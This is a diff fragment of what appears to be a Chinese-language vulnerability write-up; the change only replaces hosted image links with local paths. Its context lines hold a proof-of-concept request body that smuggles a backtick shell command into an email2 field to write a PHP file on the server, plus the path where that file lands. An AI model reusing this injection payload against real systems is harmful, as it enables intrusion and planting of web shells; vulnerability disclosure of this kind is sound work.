@@ -34,8 +34,8 @@ Content-Length: 57
 auth_method=1&pwd_policy=2&email2=`echo+"<?php+phpinfo();?>">1.php`&user_name=1
 ```
 
-![image-20240526191201899](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405261912985.png)
+![image-20240526191201899](images/RXKoq202405261912985.png)
 
 文件路径` /view/systemConfig/sys_user/1.php`
 
-![image-20240526191306904](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405261913960.png)
+![image-20240526191306904](images/KFUZy202405261913960.png)
